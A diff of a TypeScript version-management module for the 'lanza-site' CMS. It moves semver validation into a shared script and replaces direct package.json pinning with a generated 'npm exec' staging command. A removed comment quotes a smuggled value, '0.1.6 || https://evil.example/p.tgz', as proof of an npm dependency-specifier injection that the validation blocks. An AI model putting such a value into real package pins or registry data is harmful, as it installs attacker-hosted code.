@@ -1,21 +1,12 @@
-// Which version of the site software this tenant runs, and whether a newer one
-// exists. All the code (Astro site, Pages Functions, this admin app) ships as the
-// `lanza-site` npm package; the tenant's package.json pins one exact version and
-// Cloudflare installs it at build time. That pin is the whole update mechanism —
-// changing it and rebuilding IS the update.
-//
-// The npm registry is the source of truth for what's available, so there is no
-// extra service to run: it serves `dist-tags` and per-version publish times, and
-// it sends `Access-Control-Allow-Origin: *`, so the browser reads it directly.
-//
-// Two dist-tags matter:
-//   latest   — the newest release; an ordinary, optional update.
-//   critical — the OLDEST version still considered safe. A tenant below this is
-//              shown a security warning rather than a normal update offer, and
-//              the broker's fan-out may bump them without asking.
+// Registry releases and Git branch selections. The CMS build carries its own
+// version separately so a failed deployment cannot be shown as running.
+import { compareVersions, isVersion } from "../../../scripts/release-version.mjs";
+import { version as cmsVersion } from "../../../package.json";
 import { ref } from "vue";
 import { GitHubError, type GitHubClient } from "./github";
 import { REPO } from "./config";
+
+export { compareVersions, isVersion };
 
 export const PACKAGE_NAME = "lanza-site";
 const REGISTRY = `https://registry.npmjs.org/${PACKAGE_NAME}`;
@@ -29,7 +20,7 @@ export interface RegistryInfo {
 }
 
 export interface VersionState {
-  /** Version the LIVE site builds from (production branch). */
+  /** Dependency pin selected on the production branch. */
   live: string | null;
   /** Version on the drafts branch — differs only when an update is staged. */
   staged: string | null;
@@ -58,71 +49,6 @@ export const SELF_UPDATE_SINCE = "0.1.3";
 /** True if switching to `version` would leave the owner with no way back here. */
 export function strandsOwner(version: string): boolean {
   return compareVersions(version, SELF_UPDATE_SINCE) < 0;
-}
-
-// A published version number, anchored at BOTH ends. The anchors are the whole
-// point: this string becomes the VALUE of dependencies["lanza-site"], and npm
-// reads that as a dependency SPECIFIER, not as a number. Proven with a hostile
-// registry response —
-//   "0.1.6 || https://evil.example/p.tgz"
-// compares as newer than 0.1.5, clears the `critical` floor, and npm then installs
-// the package from that URL. No tarball is ever published, so provenance has
-// nothing to catch. JSON.stringify already escapes the value, so this is not JSON
-// injection; the injection is semantic, into npm's dependency grammar.
-//
-// Duplicated in the broker (lanza-broker/functions/_lib/fanout.ts) for the same
-// reason the comparator is — separate deployables, no shared package.
-const SEMVER_RE = /^\d+\.\d+\.\d+(?:-[0-9A-Za-z.-]+)?$/;
-
-/** Is this a version number we are willing to write into a package.json? */
-export function isVersion(v: unknown): v is string {
-  return typeof v === "string" && SEMVER_RE.test(v);
-}
-
-// Prerelease identifiers, compared per semver §11: dot-separated, numeric ones
-// numerically, numeric sorts below alphanumeric, and a shorter set sorts below a
-// longer one with the same prefix. String comparison alone got `rc.10` below
-// `rc.9` — the same lexical trap the 0.1.10 tests below already pin for the
-// numeric segments.
-function comparePrerelease(a: string, b: string): number {
-  const as = a.split(".");
-  const bs = b.split(".");
-  for (let i = 0; i < Math.max(as.length, bs.length); i++) {
-    const x = as[i];
-    const y = bs[i];
-    if (x === undefined) return -1;
-    if (y === undefined) return 1;
-    const xNum = /^\d+$/.test(x);
-    const yNum = /^\d+$/.test(y);
-    if (xNum && yNum) {
-      const d = Number(x) - Number(y);
-      if (d !== 0) return d < 0 ? -1 : 1;
-    } else if (xNum !== yNum) {
-      return xNum ? -1 : 1;
-    } else if (x !== y) {
-      return x < y ? -1 : 1;
-    }
-  }
-  return 0;
-}
-
-/** Compare two dotted numeric versions. -1 / 0 / 1, like a sort comparator. */
-export function compareVersions(a: string, b: string): number {
-  // Prerelease suffixes (1.2.3-beta.1) sort BEFORE their release, per semver.
-  // split(/-(.*)/) keeps the WHOLE suffix; split("-", 2) dropped everything past
-  // the first hyphen, so 1.0.0-beta-1 and 1.0.0-beta-2 compared EQUAL.
-  const [aMain, aPre = ""] = a.split(/-(.*)/);
-  const [bMain, bPre = ""] = b.split(/-(.*)/);
-  const an = aMain.split(".").map((n) => parseInt(n, 10) || 0);
-  const bn = bMain.split(".").map((n) => parseInt(n, 10) || 0);
-  for (let i = 0; i < Math.max(an.length, bn.length); i++) {
-    const d = (an[i] ?? 0) - (bn[i] ?? 0);
-    if (d !== 0) return d < 0 ? -1 : 1;
-  }
-  if (aPre && !bPre) return -1;
-  if (!aPre && bPre) return 1;
-  if (aPre && bPre) return comparePrerelease(aPre, bPre);
-  return 0;
 }
 
 /**
@@ -247,7 +173,7 @@ export function unpublishedSource(state: VersionState): boolean {
   return compareVersions(state.source, state.registry.latest) > 0;
 }
 
-/** True when the running version is older than the `critical` floor. */
+/** True when the selected pin is older than the `critical` floor. */
 export function securityUpdateRequired(state: VersionState): boolean {
   const current = state.staged ?? state.live;
   const floor = state.registry?.critical;
@@ -259,9 +185,7 @@ export function securityUpdateRequired(state: VersionState): boolean {
 // must not offer to move ONTO one: after a forced security update, the version list
 // would otherwise still invite the owner to walk straight back into it.
 //
-// This is a guard, not enforcement. The repo is theirs and they can edit
-// package.json directly; the broker's fan-out is what actually holds the line, by
-// moving them off it again. The UI's job is to not suggest it.
+// The build and verified staging paths also check the registry floor.
 export function isUnsafeVersion(version: string, state: VersionState): boolean {
   const floor = state.registry?.critical;
   return !!floor && compareVersions(version, floor) < 0;
@@ -300,8 +224,7 @@ export async function loadForcedUpdate(
   }
 }
 
-// App-wide copy of the state, so the sidebar can always show the running version
-// (and flag an update) without every pane refetching. Loaded once at boot and
+// App-wide branch and registry state for software update indicators. Loaded once at boot and
 // after an update, exactly like the pending-publish count in ui/staging.ts.
 export const versionState = ref<VersionState | null>(null);
 
@@ -314,29 +237,8 @@ export async function refreshVersionState(client: GitHubClient): Promise<void> {
   }
 }
 
-/**
- * Pin a different version on the drafts branch. Like every other CMS change this
- * is staged, not live: publishing merges it to the production branch, which is
- * what makes Cloudflare rebuild onto the new code.
- */
-export async function setPinnedVersion(client: GitHubClient, version: string): Promise<void> {
-  // Last gate before the write. fetchRegistry already filters, but this is the
-  // function that puts a string into npm's dependency grammar, so it checks for
-  // itself rather than trusting its caller — the value may have come from a
-  // registry response, a route param or a future caller that has no idea.
-  if (!isVersion(version)) {
-    throw new Error(`Refusing to pin ${PACKAGE_NAME} to "${version}" — not a version number.`);
-  }
-
-  const head = await client.workingHead();
-  const { data, sha } = await client.loadJson("package.json", head);
-  const deps = (data.dependencies ?? {}) as Record<string, string>;
-  if (deps[PACKAGE_NAME] === version) return;
-
-  // Publish the new pin and removal of an obsolete npm lockfile in one staging
-  // commit. A failure or concurrent edit must not leave half an update behind.
-  data.dependencies = { ...deps, [PACKAGE_NAME]: version };
-  await client.commitChecked(head, [{
-    path: "package.json", text: JSON.stringify(data, null, 2) + "\n", sha,
-  }], `lanza: use ${PACKAGE_NAME} ${version}`, ["package-lock.json"]);
+/** Use a released CLI that supports verified staging even on older tenant pins. */
+export function stageUpdateCommand(version: string): string {
+  if (!isVersion(version)) throw new Error("Choose an exact published version.");
+  return `npm exec --yes --ignore-scripts --package=lanza-site@${cmsVersion} -- lanza stage-update ${version}`;
 }
